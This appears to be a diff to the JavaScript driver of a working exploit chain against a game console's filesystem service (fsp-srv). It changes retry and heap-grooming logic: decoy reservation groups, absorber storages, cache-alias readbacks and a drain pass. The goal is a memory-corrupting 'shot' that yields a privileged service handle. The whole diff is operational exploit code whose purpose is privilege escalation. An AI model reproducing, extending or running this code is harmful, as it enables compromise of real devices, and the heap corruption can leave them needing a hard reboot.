@@ -7,10 +7,8 @@
 
 import coreRuntime, {waitMs} from "./core/runtime.mjs";
 import {PAYLOAD_VERSION} from "./version.mjs";
-import {advanceShotPlan, classifyShotVerdict, createFspIdentityConfig, DEFAULT_TRIGGER_DELAY_NS,
-    nextShotStreak, planAimLadder, planNextAttemptConfig,
-    deriveMarkerOffset, LOG_RELAY_HOST, LOG_RELAY_PORT,
-    planShotComposition, VERBOSE_LOGGING} from "./core/config.mjs";
+import {createFspIdentityConfig, DEFAULT_TRIGGER_DELAY_NS,
+    LOG_RELAY_HOST, LOG_RELAY_PORT, VERBOSE_LOGGING} from "./core/config.mjs";
 import {
     borrowRawThreadScheduling,
     openFspSessions,
@@ -28,9 +26,14 @@ import {
     prepareDirectAliasState,
     installDirectPin,
     installCacheAlias,
-    openPrePinConditioning
+    closeCandidateAnchor,
+    closeAnchorDecoy,
+    discardAnchorDecoy,
+    openAliasAbsorber,
+    openAnchorDecoy,
+    openCandidateAnchor
 } from "./core/steps/alias.mjs";
-import {cleanupRegimeDrain, runRegimeGate} from "./core/steps/regime.mjs";
+import {cleanupRegimeDrain, runRegimeGate, runRetryDrain} from "./core/steps/regime.mjs";
 import {
     prepareReleaseNeighbors,
     captureReleaseBaseline,
@@ -47,7 +50,10 @@ import {createFspIdentityHelpers} from "./core/helpers/index.mjs";
 import {canSafelyRetryAttempt, isSafeToRestartAfterFailure} from "./core/helpers/safety-verdict.mjs";
 import {runPromotionStep} from "./core/steps/promotion.mjs";
 import {releaseClassPageBursts} from "./core/helpers/class-page.mjs";
+import {launchVmCopyWavePool, stopVmCopyWaveExecutor} from "./core/helpers/wave-vm.mjs";
+import {createVmCopySeriesExecutor} from "./core/helpers/wave-vm-series.mjs";
 import {
+    aliasStorageLabel,
     formatAddressResults,
     formatAliasInstallResult,
     formatAliasPrefixProbe,
@@ -67,6 +73,9 @@ import {
     formatAttemptStateLine,
     formatRegimeLine,
     formatHeapCounter,
+    formatHeapTraceLine,
+    formatCounterDeltaVector,
+    formatCounterVector,
     formatOpenFootprint,
     heapCounterAt
 } from "./core/log-format.mjs";
@@ -85,23 +94,46 @@ import {
 
 const {
     TICK_CALIBRATION_KEEP_WITHIN,
+    allocPage,
     beginAllocationTracking,
     calibrateSystemTickFrequency,
     checkWindow,
+    closeHandle,
     endAllocationTracking,
     extractRoleTimings,
     formatTickHz,
+    frameArgSlot,
     freeTrackedAllocations,
+    ipcStorageRead,
+    openContentStorage,
     readAllocationCounters,
+    write64
 } = coreRuntime;
 
 /*
- * Attempts a production run may spend: one per burst entry. The sweep is six sizes (0 to 5 pages
- * held, runs of two to seven pages). A run that reads six full shorts has proven Z >= 8, where
- * the calibrated aim cannot reach.
+ * Attempts a production run may spend. Every attempt fires the same shot (one held class-2 page,
+ * aim 0x670), so the budget is the retry count for a boot whose heap misses or whose address
+ * stage finds nothing.
  */
-const BASE_ATTEMPTS = 6;
+const BASE_ATTEMPTS = 3;
 const RETRY_PAUSE_MS = 100;
+
+/*
+ * Extra absorbers a rescue attempt may open inside the anchor window. A clean miss with every
+ * witness unchanged is the family where the class-51 stock kept every open on stock chunks.
+ * The class-55 slab (five chunks) carves before the class-51 one at the sixth content storage
+ * open and would push the class-51 slab three pages above the anchor; the rescue holds a decoy
+ * reservation group below the anchor and releases it before that open so the class-55 carve
+ * takes the decoy's block instead of the front. With the decoy, one rescue attempt can spend
+ * up to five extras (ten content storages open at once, the session's ten-storage table) and
+ * cover stock up to 9. The clean miss jumps three extras at a time, so the three base attempts
+ * cover stock 5 to 9 in two rescue attempts instead of stopping at 6.
+ */
+const STOCK_RESCUE_MAX_EXTRAS = 5;
+const STOCK_RESCUE_EXTRAS_STEP = 3;
+
+/* The class-55 slab holds five chunks; the sixth content storage open is where it carves. */
+const CLASS55_SLAB_CHUNKS = 5;
 
 // ----- Entry point -----
 
@@ -137,7 +169,6 @@ export async function run() {
                 return previousLog.apply(this, args);
             };
             relayLog.clear = previousLog.clear;
-            relayLog.requestFrame = previousLog.requestFrame;
             globalThis.log = relayLog;
         }
     }
@@ -149,19 +180,13 @@ export async function run() {
         stopLogPromise: Promise.resolve(),
         verbosityLogPromise: Promise.resolve(),
         currentAttempt: 0,
-        /*
-         * The index every per-attempt schedule reads. It equals `currentAttempt` until a hit is
-         * replayed, which holds it while the attempt number grows, so the retry fires the same
-         * burst, floors, marker and warm-up as the attempt that proved the geometry.
-         */
-        configAttempt: 1,
-        replayIndex: 0,
-        replayTotal: 0,
         runStartedAt: null,
         /* The pin cost a wave measured, kept across attempts because it is a build property. */
         pinCostReference: null,
-        /* The safe shot plan, resolved once per run; null keeps the calibrated aim. */
-        shotPlan: null,
+        /* Handles that answered ResultBusy once; the kernel will not pause them on later freezes. */
+        busyThreadHandles: new Set(),
+        /* Extra absorber storages armed by a clean miss; kept across attempts like the pin cost. */
+        stockRescueExtras: 0,
         /* The attempt that ended the loop, read once after it returns for the run summary. */
         lastAttemptResult: null
     };
@@ -253,15 +278,24 @@ export async function run() {
             return;
         }
 
+        /* The attempt loop keeps the drain card while the boot gate played no phase: a retry
+         * whose attempt readback did not confirm the alias gets it before the next attempt. */
+        const drainState = {played: regimeGate.played === true, passes: 0};
+
         await log("Starting attempts.");
 
-        await runAttemptLoop({defaultTimingConfig, runControl, runTotals});
+        await runAttemptLoop({defaultTimingConfig, runControl, runTotals, drainState});
 
-        /* The gate's drain files go back only here, after the attempts: deleting them inside the
-         * gate would feed the next cycle's create through the deferred returns, which is the
-         * recycling the monotonic cycle exists to avoid. */
-        await cleanupRegimeDrain({config: defaultTimingConfig});
-        await logRunFailureSummary({runControl, runTotals});
+        /* The drain files, gate or retry pass, go back only here, after the attempts: deleting
+         * them inside the gate would feed the next cycle's create through the deferred returns,
+         * which is the recycling the monotonic cycle exists to avoid. */
+        await cleanupRegimeDrain();
+
+        if (defaultTimingConfig.BENCH_STOP_AFTER === "alias") {
+            await log(formatBenchAliasSummary(runTotals, runControl.currentAttempt));
+        } else {
+            await logRunFailureSummary({runControl, runTotals});
+        }
     } catch (error) {
         await log("Unexpected error. Checking cleanup status.");
 
@@ -293,19 +327,10 @@ export async function run() {
 // ----- Attempt retry loop -----
 
 /** Run attempts until one succeeds, the state turns unsafe, the user stops the run, or the retry limit is reached. */
-async function runAttemptLoop({defaultTimingConfig, runControl, runTotals}) {
-    let attemptLimit = BASE_ATTEMPTS;
+async function runAttemptLoop({defaultTimingConfig, runControl, runTotals, drainState}) {
     const hitReplayAttempts = Number.isInteger(defaultTimingConfig.HIT_REPLAY_ATTEMPTS) &&
         defaultTimingConfig.HIT_REPLAY_ATTEMPTS > 0 ? defaultTimingConfig.HIT_REPLAY_ATTEMPTS : 0;
-
-    /*
-     * The index every per-attempt schedule reads, and the replays still owed at it. Only a full
-     * short advances it: a hit holds (the run is exactly the dose, so the next page charged is
-     * the over-carve) and so does an attempt that read no usable verdict
-     * (`planNextAttemptConfig`).
-     */
-    let configAttempt = 1;
-    let replaysLeft = 0;
+    let attemptLimit = BASE_ATTEMPTS;
     let replayArmed = false;
 
     for (let attempt = 1; attempt <= attemptLimit; attempt++) {
@@ -320,14 +345,6 @@ async function runAttemptLoop({defaultTimingConfig, runControl, runTotals}) {
         await logMilestone("======== ATTEMPT " + attempt + " ========");
 
         runControl.currentAttempt = attempt;
-        runControl.configAttempt = configAttempt;
-        runControl.replayIndex = 0;
-        runControl.replayTotal = 0;
-
-        if (replaysLeft > 0) {
-            runControl.replayIndex = hitReplayAttempts - replaysLeft + 1;
-            runControl.replayTotal = hitReplayAttempts;
-        }
 
         if (isVerboseLogging()) {
             await verboseLog("Cache floors: window=0x" +
@@ -362,89 +379,12 @@ async function runAttemptLoop({defaultTimingConfig, runControl, runTotals}) {
             return;
         }
 
-        /*
-         * The verdict is what the sweep is allowed to rest on, so it is read once and names its
-         * own limits: only a short whose copy ran every step authorises one more held page.
-         */
-        const verdict = classifyShotVerdict({state: result.aliasReadbackState,
-            miss: result.aliasReadbackMiss});
-        const copyComplete = Number(result.aliasStepsExpected) > 0 &&
-            Number(result.aliasStepsCompleted) === Number(result.aliasStepsExpected);
-        /*
-         * The dose is the other half of the proof. Under-delivery lands the buffer farther from
-         * the array, so a short read with a partial dose says the dose was small, not that the run
-         * is big. One wave that carried the full dose is enough to make the readback speak.
-         */
-        const doseProof = Number(result.doseFullWaves) > 0;
-        /*
-         * A hit whose address stage ran and failed is replayed instead of advancing the sweep:
-         * the readback proved the geometry, and the address miss does not refute it. A blind
-         * search says the same thing one stage earlier (ALIAS-48): the hit is proven, the miss
-         * is downstream of it. The quota is armed once per run, so a boot where the address
-         * stage never qualifies still ends on its attempt limit instead of replaying forever.
-         */
-        const hitNeedsReplay = verdict === "hit" &&
-            (result.searchBlind === true ||
-                (result.addressAttempted === true && result.addressQualified !== true));
-        const replayPlan = planNextAttemptConfig({configAttempt, replaysLeft, hitNeedsReplay,
-            replayLimit: replayArmed ? 0 : hitReplayAttempts, verdict, copyComplete, doseProof});
+        const unsafeReadback = describeUnsafeReadback(result);
 
-        if (replayPlan.armed) {
-            const reason = result.addressFailureReason
-                ? " (" + String(result.addressFailureReason).replace(/-/g, " ") + ")" : "";
-
-            attemptLimit += hitReplayAttempts;
-            replayArmed = true;
-            await log("Safe shot hit, but the address stage was not qualified" + reason +
-                ": the shot proved the geometry, so the next " + hitReplayAttempts +
-                " attempts replay the same configuration instead of moving to the next one.");
-        } else if (replayPlan.configAttempt === configAttempt) {
-            /*
-             * Name every hold. A sweep that stops climbing looks like a struck attempt in the
-             * log, and the reason is the whole safety argument of the burst arm.
-             */
-            if (verdict === "hit") {
-                await log("Safe shot hit: the sweep holds configuration " + configAttempt +
-                    " because the hit landed when the run was exactly the dose, and one more held page would be the over-carve.");
-            } else if (verdict !== "short") {
-                await log("Attempt read no usable verdict (" + verdict + " · copy-steps=" +
-                    Number(result.aliasStepsCompleted || 0) + "/" +
-                    Number(result.aliasStepsExpected || 0) + "), so the sweep holds configuration " +
-                    configAttempt + " instead of charging another page on it.");
-            } else if (doseProof !== true) {
-                await log("Safe shot read short, but no copy wave carried the full dose (0 of " +
-                    Number(result.doseWaves || 0) + " waves), so the sweep holds configuration " +
-                    configAttempt + " instead of charging a page on a short that only proves the dose was small.");
-            } else {
-                await log("Safe shot read short, but the copy stopped at " +
-                    Number(result.aliasStepsCompleted || 0) + "/" +
-                    Number(result.aliasStepsExpected || 0) + " steps, so the sweep holds configuration " +
-                    configAttempt + " instead of charging another page on an incomplete proof.");
-            }
-        }
-
-        configAttempt = replayPlan.configAttempt;
-        replaysLeft = replayPlan.replaysLeft;
-
-        /*
-         * The safe shot plan decides here, before the readback-failure accounting: a rung is
-         * safe on its own, so the plan only moves on after a verdict that proved the array
-         * intact, and it stops on anything else. A damaged array must never be followed by a
-         * longer aim, which is the whole reason the plan exists.
-         */
-        const shotDecision = decideNextShot(runControl, result);
-
-        if (shotDecision?.action === "abort" || shotDecision?.action === "stop") {
-            await log(shotDecision.message);
+        if (unsafeReadback) {
+            await log(unsafeReadback);
             await logSafePowerOffStatus(result);
             return;
-        }
-
-        if (shotDecision?.action === "advance" && attempt === attemptLimit) {
-            await log("Safe shot read back short on the run's last attempt: the array is intact, " +
-                "but the attempt budget ends here, so no longer aim is fired.");
-        } else if (shotDecision?.action === "advance" || shotDecision?.action === "hold") {
-            await log(shotDecision.message);
         }
 
         /*
@@ -453,12 +393,32 @@ async function runAttemptLoop({defaultTimingConfig, runControl, runTotals}) {
          * next attempt would aim the same longer shot into a corrupted slab, so the run stops
          * here instead of adding damage to a heap that is no longer the calibrated one.
          */
-        if (result.aliasReadbackState === "displaced" &&
-            defaultTimingConfig.STOP_ON_DISPLACED_READBACK === true) {
+        if (result.aliasReadbackState === "displaced") {
             await log("The readback found the marker inside the descriptor array: this aim was longer than the distance, so the copy already rewrote the array. Stopping instead of shooting the same shot again.");
             await log("State is safe to restart, but the heap is no longer the calibrated one: reboot the console hard (hold power 15 seconds) before the next run.");
             await logSafePowerOffStatus(result);
             return;
+        }
+
+        /*
+         * An `aliased` readback proves the shot reached the array's distance. The address
+         * copies then run on the same heap, so a failure there says discovery missed, not that
+         * the shot was wrong: the run gets HIT_REPLAY_ATTEMPTS extra attempts at the same shot.
+         * One quota per run, so a boot whose address stage never qualifies cannot loop forever.
+         */
+        const hitNeedsReplay = result.aliasReadbackState === "aliased" &&
+            (result.searchBlind === true ||
+                (result.addressAttempted === true && result.addressQualified !== true));
+
+        if (hitNeedsReplay && !replayArmed && hitReplayAttempts > 0) {
+            const reason = result.addressFailureReason
+                ? " (" + String(result.addressFailureReason).replace(/-/g, " ") + ")" : "";
+
+            attemptLimit += hitReplayAttempts;
+            replayArmed = true;
+            await log("The alias hit, but the address stage was not qualified" + reason +
+                ": the shot proved the geometry, so the run gets " + hitReplayAttempts +
+                " extra attempts at the same shot instead of ending on the address miss.");
         }
 
         if (attempt === attemptLimit) {
@@ -467,8 +427,88 @@ async function runAttemptLoop({defaultTimingConfig, runControl, runTotals}) {
             return;
         }
 
+        /*
+         * A clean miss (readback original, total, no witness aliased) is the only outcome that
+         * can mean the class-51 stock kept every anchor-window open on stock chunks. The next
+         * attempt spends three more absorbers inside the window, and the one after that five:
+         * with the decoy group diverting the class-55 slab carve, those two rescue attempts
+         * cover stock 5 to 9. Working stocks never reach this branch because they hit.
+         */
+        if (isStockRescueMiss(result)) {
+            const currentExtras = Number(runControl.stockRescueExtras) || 0;
+            const nextExtras = Math.min(currentExtras + STOCK_RESCUE_EXTRAS_STEP, STOCK_RESCUE_MAX_EXTRAS);
+
+            if (nextExtras > currentExtras) {
+                runControl.stockRescueExtras = nextExtras;
+                await log("Stock rescue: clean miss with no witness aliased; the next attempt opens " +
+                    nextExtras + " extra absorber storage(s) inside the anchor window and holds a decoy group below the anchor.");
+            }
+        }
+
+        /*
+         * The boot gate drains only when the starting level sits above the band, so a fresh boot
+         * usually leaves the drain card unplayed. A retry whose attempt readback did not confirm
+         * the alias spends it here. The blind and address retries stay out: their readback reads
+         * `aliased`, and those either hit already or start beyond what the battery can close.
+         */
+        if (!drainState.played && result.aliasReadbackState !== "aliased") {
+            drainState.passes += 1;
+            await log("The alias was not confirmed on this attempt and the drain has not been played; draining the heap window before the retry.");
+            const retryDrain = await runRetryDrain({config: defaultTimingConfig, pass: drainState.passes});
+
+            drainState.played = retryDrain.played === true;
+
+            if (retryDrain.ok === false) {
+                await log("REGIME RETRY: drain setup failure (" + String(retryDrain.error) +
+                    "); the retry runs unaided.");
+            }
+        }
+
         await waitMs(RETRY_PAUSE_MS);
     }
+}
+
+/**
+ * A clean miss whose witnesses all stayed unchanged: the readback saw the array intact and the
+ * attempt left no alias behind. That is the silhouette of a class-51 stock outside the handled
+ * range, so the next attempt may spend extra absorbers in the anchor window.
+ */
+function isStockRescueMiss(result) {
+    return result.aliasReadbackState === "original" &&
+        result.aliasReadbackMiss === "total" &&
+        !result.aliasSwapTarget;
+}
+
+/**
+ * Name the readback outcomes that authorise no further attempt: a descriptor that moved, a state
+ * the readback cannot tell, or a total miss with a moved canary (the readback primes two of the
+ * ten descriptors, so a write past them reads total while the canary saw it). A hit, a clean miss,
+ * a displaced readback (stopped by its own guard) and a run that never read a readback return null.
+ */
+function describeUnsafeReadback(result) {
+    const state = result.aliasReadbackState;
+
+    if (!state || state === "aliased" || state === "displaced") {
+        return null;
+    }
+
+    const reboot = " Reboot the console hard (hold power 15 seconds) before the next run.";
+    const canaryMoved = Number(result.canaryFlipWaves) > 0 ||
+        Number(result.canaryTypeFlipWaves) > 0 || Number(result.canaryReadFailWaves) > 0;
+
+    if (state === "original") {
+        if (result.aliasReadbackMiss !== "total") {
+            return "The readback found the array's bytes intact but a primed descriptor moved: the copy may have entered the descriptor array, so the run stops here instead of firing the same shot again." + reboot;
+        }
+
+        if (canaryMoved) {
+            return "The readback missed below the array, but the canary moved: the copy may have landed past the primed slots, so the run stops here instead of firing the same shot again." + reboot;
+        }
+
+        return null;
+    }
+
+    return "The readback is " + state + ": the copy's landing cannot be told, so the run stops here." + reboot;
 }
 
 function accumulateRunTotals(runTotals, result) {
@@ -535,14 +575,21 @@ async function logRunFailureSummary({runControl, runTotals}) {
     }
 }
 
+function formatBenchAliasSummary(runTotals, attempts) {
+    const bursts = Array.isArray(runTotals.aliasHitBursts) && runTotals.aliasHitBursts.length
+        ? " · hit bursts=" + runTotals.aliasHitBursts.join(",") : "";
+
+    return "BENCH alias readbacks: aliased=" + Number(runTotals.aliasConfirmed || 0) +
+        " original=" + Number(runTotals.aliasOriginal || 0) +
+        " displaced=" + Number(runTotals.aliasDisplaced || 0) +
+        " failed=" + Number(runTotals.aliasReadbackFailed || 0) +
+        " across " + Number(attempts || 0) + " attempts" + bursts + ".";
+}
+
 async function runTrackedAttempt(runControl = null) {
     coreRuntime.resetStorageReadProtocol();
 
     const attemptState = createAttemptState();
-
-    /* The loop decides the replay; the attempt line has to say which sample this was. */
-    attemptState.replayIndex = runControl?.replayIndex || 0;
-    attemptState.replayTotal = runControl?.replayTotal || 0;
 
     const tracker = beginAllocationTracking();
 
@@ -632,8 +679,7 @@ async function runTrackedAttempt(runControl = null) {
     if (completedWithCleanSession) {
         await clearVisualLog();
         const elapsedSeconds = ((Date.now() - runControl?.runStartedAt) / 1000).toFixed(1);
-        await log("You just Civ Sevened your machine in " + elapsedSeconds + " s" +
-            formatBurstNote(attemptState) + ", congrats!");
+        await log("You just Civ Sevened your machine in " + elapsedSeconds + " s, congrats!");
         await log("Cleanup verified: the god fsp-srv handle and its storage remain.");
     }
 
@@ -650,32 +696,17 @@ async function runTrackedAttempt(runControl = null) {
  * and records how much cleanup the attempt already owes when a phase gives up.
  */
 async function runPayload(attemptState, runControl = null) {
-    /*
-     * Every per-attempt schedule reads the configuration index, not the attempt number: a replay
-     * holds the index, so the retry rebuilds the same burst, floors, marker and warm-up as the
-     * attempt that proved the geometry.
-     */
-    const scheduleAttempt = runControl?.configAttempt || 1;
-    const shotPlan = resolveShotPlan(runControl);
-    const shot = currentShot(shotPlan);
-    const config = createFspIdentityConfig({shot, attempt: scheduleAttempt});
+    const config = createFspIdentityConfig();
 
     if (!Number.isSafeInteger(attemptState.markerOffset)) {
-        attemptState.markerOffset = resolveMarkerOffset(config, scheduleAttempt);
+        attemptState.markerOffset = config.MARKER_OFFSET;
     }
 
-    attemptState.shotRung = shot ? {index: shotPlan.index, total: shotPlan.shots.length,
-        runPages: shot.runPages, guardCount: shot.guardCount, guardRoles: shot.guardRoles,
-        payloadBytes: shot.payloadBytes, aim: shot.aim} : null;
     /*
-     * The burst count this attempt is about to hold, so the line that carries the verdict also
-     * carries the run size it was tried on. `null` keeps the token off a disarmed run.
+     * The burst count this attempt holds, so the line that carries the verdict also carries the
+     * run size it was tried on.
      */
-    attemptState.burstPages = config.BURST_PAGE_SCHEDULE.length ? config.CLASS_PAGE_BURST_PAGES : null;
-
-    if (shot) {
-        await logMilestone(formatShotRung(shot, shotPlan));
-    }
+    attemptState.burstPages = config.CLASS_PAGE_BURST_PAGES;
 
     /*
      * A pin cost an earlier attempt measured is a build property, so it carries over: the
@@ -696,10 +727,7 @@ async function runPayload(attemptState, runControl = null) {
         await verboseLog("Trigger delay: " + attemptState.triggerDelayUs + "µs after the guard signal.");
     }
 
-    const helpers = createFspIdentityHelpers({
-        optimizeRootCandidateScan: true,
-        collectRootScanTiming: true
-    });
+    const helpers = createFspIdentityHelpers();
 
     if (typeof checkWindow !== "function" ||
         typeof extractRoleTimings !== "function") {
@@ -732,26 +760,11 @@ async function runPayload(attemptState, runControl = null) {
  * pipeline running, or false after cleaning up whatever it had already done.
  */
 async function runGuardedPhases(ctx) {
-    if (ctx.config.FREEZE_GAME_THREADS === true && ctx.config.FREEZE_AT === "start") {
-        await applyThreadFreeze(ctx);
-    }
+    await applyThreadFreeze(ctx);
 
     if (!await openStorageAndWorkers(ctx)) {
         return;
     }
-
-    const prePinResult = await openPrePinConditioning({
-        config: ctx.config,
-        pktBuf: ctx.pktBuf,
-        rootSession: ctx.handles.rootSession
-    });
-
-    if (!prePinResult.ok) {
-        await log("Pre-pin conditioning failed.");
-        return;
-    }
-
-    ctx.handles.prePinGroups = prePinResult.groups || [];
 
     if (!await prepareDirectPinPhase(ctx)) {
         return;
@@ -762,6 +775,16 @@ async function runGuardedPhases(ctx) {
     }
 
     if (!await installAliasPhase(ctx, ctx.directAliasState)) {
+        return;
+    }
+
+    if (ctx.config.BENCH_STOP_AFTER === "alias") {
+        await log("BENCH: cache alias readback recorded; stopping this attempt before memory search.");
+        await stopWithCleanup(ctx, {
+            reason: "Bench stop after the cache alias; skipping the memory search, address qualification and promotion.",
+            candidateCacheNeedsRetirement: Boolean(ctx.alias?.candidateCacheNeedsRetirement),
+            workerStateSafe: ctx.alias?.workerStateSafe === true
+        });
         return;
     }
 
@@ -781,6 +804,60 @@ async function runGuardedPhases(ctx) {
 }
 
 // ----- Pipeline phases -----
+
+/**
+ * Prime and close content storages before the first attempt's baseline, to land the buffer
+ * manager in the state every sweep attempt leaves behind: free high (~0x234000) and the window's
+ * blocks recycled. The gesture is prepareReleaseNeighbors without the sweep: open, 16 block reads
+ * of 0x4000, close. No write, no handle kept.
+ */
+async function warmupHeapBeforeAttempt(ctx) {
+    const {config, handles} = ctx;
+    const startedAt = Date.now();
+    const primeBuffer = allocPage(0x1000);
+    let primed = 0;
+    let failed = 0;
+
+    if (!primeBuffer) {
+        await log("HEAP WARMUP: skipped (no prime buffer).");
+        return;
+    }
+
+    for (let storageIndex = 0; storageIndex < config.WARMUP_NEIGHBORS; storageIndex++) {
+        const storageHandle = openContentStorage(handles.rootSession);
+
+        if (!storageHandle) {
+            failed++;
+            break;
+        }
+
+        let primeOk = true;
+
+        for (let blockIndex = 0; blockIndex < config.WARMUP_PRIME_BLOCKS; blockIndex++) {
+            const readResult = ipcStorageRead(storageHandle, blockIndex * config.CONTROL_SIZE, 16, primeBuffer);
+
+            if (readResult.error !== 0) {
+                primeOk = false;
+                break;
+            }
+        }
+
+        closeHandle(storageHandle);
+
+        if (!primeOk) {
+            failed++;
+            break;
+        }
+
+        primed++;
+    }
+
+    if (isVerboseLogging()) {
+        await verboseLog("HEAP WARMUP: primed=" + primed + "/" + config.WARMUP_NEIGHBORS +
+            " failed=" + failed + " · blocks=" + config.WARMUP_PRIME_BLOCKS +
+            " · " + (Date.now() - startedAt) + " ms");
+    }
+}
 
 /**
  * S1 to S3 plus the heap baseline: everything an attempt needs before any worker
@@ -831,6 +908,18 @@ async function prepareFileSystemResources(ctx) {
         await beginCleanupLog(attemptState);
         helpers.cleanup(ctx.handles);
         return {ok: false};
+    }
+
+    if (ctx.runControl?.currentAttempt === 1) {
+        await warmupHeapBeforeAttempt(ctx);
+
+        /*
+         * Counter 3 is a floor, not a counter (ALLOC-91): the first read after the warm-up still
+         * carries the low watermark left by the priming reads and clears it to the current free;
+         * the baseline read that follows is the honest one and sees the free the closed storages
+         * gave back. No allocation happens between the two reads.
+         */
+        readAllocationCounters(ctx.handles.rootSession, ctx.pktBuf);
     }
 
     ctx.heapBaseline = readAllocationCounters(ctx.handles.rootSession, ctx.pktBuf);
@@ -929,10 +1018,6 @@ async function openStorageAndWorkers(ctx) {
 
     ctx.buffers = buffers;
     ctx.renamePathBuffers = {
-        fillerSource: {address: buffers.fillerBuf0, size: 16,
-            expected: buffers.fillerSrc},
-        fillerDestination: {address: buffers.fillerBuf1, size: 0x7F0,
-            expected: buffers.fillerDst},
         guardSource: {address: buffers.guardBuf0, size: 0x301,
             expected: buffers.guardPath},
         guardDestination: {address: buffers.guardBuf1, size: 0x301,
@@ -943,8 +1028,6 @@ async function openStorageAndWorkers(ctx) {
         config,
         canaryBufMem: buffers.canaryBufMem,
         canaryPath: scratch.canaryPath,
-        fillerBuf0: buffers.fillerBuf0,
-        fillerBuf1: buffers.fillerBuf1,
         fragmentBufs: buffers.fragmentBufs,
         guardBuf0: buffers.guardBuf0,
         guardBuf1: buffers.guardBuf1,
@@ -959,8 +1042,7 @@ async function openStorageAndWorkers(ctx) {
     ctx.packets = packets;
 
     const pathPair = await checkPathPair({
-        config, helpers, SCRATCH_DIR: scratch.SCRATCH_DIR,
-        fillerDst: buffers.fillerDst, fillerSrc: buffers.fillerSrc,
+        helpers, SCRATCH_DIR: scratch.SCRATCH_DIR,
         guardPath: buffers.guardPath, guardPathC: buffers.guardPathC,
         pktBuf: ctx.pktBuf,
         rootSession: handles.rootSession,
@@ -993,10 +1075,12 @@ async function openStorageAndWorkers(ctx) {
 
     const waveInfrastructure = await prepareWaveInfrastructure({
         config, helpers, REQ: packets.REQ,
-        clearPkt: packets.clearPkt, pinPkt: packets.pinPkt,
+        clearPkt: packets.clearPkt,
+        pinPkt: packets.pinPkt,
         prePkt: packets.prePkt, rootClones: handles.rootClones,
         saveClones: handles.saveClones,
         rootSession: handles.rootSession,
+        scheduling: ctx.rawScheduling,
         storageHandle: handles.storageHandle,
         triggerBuf: buffers.triggerBuf,
         triggerHandle: handles.triggerHandle
@@ -1021,14 +1105,123 @@ async function prepareCandidatePhase(ctx) {
     const candidateReady = true;
     const workerStateSafe = ctx.workerStateSafe === true;
 
-    const candidate = await prepareCandidateStorage({
-        config, helpers: ctx.helpers,
-        candidateReady,
+    const rescueExtras = clampStockRescueExtras(ctx.runControl?.stockRescueExtras);
+    const rescueMode = rescueExtras > 0;
+
+    ctx.attemptState.stockRescueExtras = rescueExtras;
+
+    let decoy = null;
+    let openStorages = countContentStoragesOpen(handles);
+
+    if (rescueMode) {
+        const openedDecoy = await openAnchorDecoy({
+            pktBuf: ctx.pktBuf,
+            rootSession: handles.rootSession
+        });
+
+        if (openedDecoy.ok === true) {
+            decoy = {group: openedDecoy.group, released: false};
+            await log("Anchor decoy: one reservation group held below the anchor for the class-55 slab carve.");
+        } else {
+            await log("Anchor decoy: open failed (" + (openedDecoy.error || "unknown") +
+                "); the rescue attempt continues without the decoy.");
+        }
+    }
+
+    const anchor = await openCandidateAnchor({
         pktBuf: ctx.pktBuf,
-        rootSession: handles.rootSession,
-        storageHandle: handles.storageHandle,
-        workerStateSafe
+        rootSession: handles.rootSession
     });
+
+    if (!anchor.ok) {
+        if (decoy && !decoy.released) {
+            decoy.released = true;
+            discardAnchorDecoy(decoy.group, ctx.pktBuf);
+        }
+
+        await log("Candidate anchor failed: " + anchor.error);
+        await stopWithCleanup(ctx, {
+            reason: "Candidate anchor reservation group failed; skipping the candidate open.",
+            workerStateSafe
+        });
+        return false;
+    }
+
+    ctx.attemptState.anchorGroups = anchor.groups.length;
+
+    let candidate;
+
+    try {
+        /*
+         * The absorber opens while the anchor group holds its three-page block, right before the
+         * candidate: its class-51 chunk is the last stock chunk when the stock spans five opens
+         * (the candidate then carves the slab above the anchor), or it carves that slab itself
+         * and owns chunk 0, where the shot lands. A carved absorber is released before the
+         * candidate open: its chunk 0 returns to the slab, the candidate takes it and the
+         * readback answers aliased directly. When it took a stock chunk instead it stays open,
+         * the candidate carves chunk 0, and the oracle below still covers a pin landing.
+         *
+         * A rescue attempt (armed by a previous clean miss) keeps every absorber open and adds
+         * extra ones before the candidate: each extra consumes one more class-51 stock chunk,
+         * so the candidate or the last extra carves the slab above the anchor. Every primed
+         * absorber joins the witness list the cross-read walks. The rescue also holds a decoy
+         * reservation group before the anchor and releases it just before the sixth content
+         * storage open: the class-55 slab carve that arrives there takes the decoy's block from
+         * bin 3 instead of the overflow front, so the class-51 slab still lands directly above
+         * the anchor when the stock runs past five opens.
+         */
+        const absorber = await openAliasAbsorber({
+            helpers: ctx.helpers,
+            pktBuf: ctx.pktBuf,
+            rootSession: handles.rootSession
+        });
+
+        ctx.absorber = absorber;
+        handles.absorberHandle = absorber.handle || 0;
+
+        if (absorber.handle) {
+            openStorages++;
+        }
+
+        if (absorber.ok) {
+            ctx.attemptState.absorberPrimeHex = absorber.primeHex;
+        } else {
+            await log("Absorber storage: " + (absorber.handle ? "not primed" : "open failed") +
+                " (" + absorber.error + "); continuing without it.");
+        }
+
+        if (rescueMode) {
+            if (absorber.carved && isVerboseLogging()) {
+                await verboseLog("Absorber storage: rescue mode keeps the carved absorber open as a witness.");
+            }
+        } else if (absorber.carved) {
+            await releaseCarvedAbsorber(ctx);
+        }
+
+        ctx.attemptState.absorberWitnesses = collectAbsorberWitnesses(ctx);
+
+        if (rescueMode) {
+            openStorages = await openRescueAbsorbers(ctx, rescueExtras, openStorages, decoy);
+        }
+
+        await releaseDecoyBeforeSixthOpen(ctx, decoy, openStorages);
+
+        candidate = await prepareCandidateStorage({
+            config, helpers: ctx.helpers,
+            candidateReady,
+            pktBuf: ctx.pktBuf,
+            rootSession: handles.rootSession,
+            storageHandle: handles.storageHandle,
+            workerStateSafe
+        });
+    } finally {
+        if (decoy && !decoy.released) {
+            decoy.released = true;
+            discardAnchorDecoy(decoy.group, ctx.pktBuf);
+        }
+
+        await closeCandidateAnchor(anchor.groups, ctx.pktBuf, handles.rootSession);
+    }
 
     ctx.candidate = candidate;
 
@@ -1038,6 +1231,7 @@ async function prepareCandidatePhase(ctx) {
      */
     ctx.attemptState.candidateOpenCounters = candidate?.openCounters || null;
     ctx.attemptState.baselinesOpenCounters = candidate?.baselinesCounters || null;
+    ctx.attemptState.storagePrimeHex = candidate?.storagePrimeHex || null;
 
     await logMilestone(createCandidateStorageMessage(candidate));
 
@@ -1061,6 +1255,11 @@ async function prepareCandidatePhase(ctx) {
         }
     }
 
+    if (candidate?.storagePrimeCounters && isVerboseLogging()) {
+        await verboseLog("OPEN: label=storage-reprime" +
+            formatOpenFootprint(candidate.storagePrimeCounters.before, candidate.storagePrimeCounters.after));
+    }
+
     handles.candidateHandle = candidate?.candidateHandle || 0;
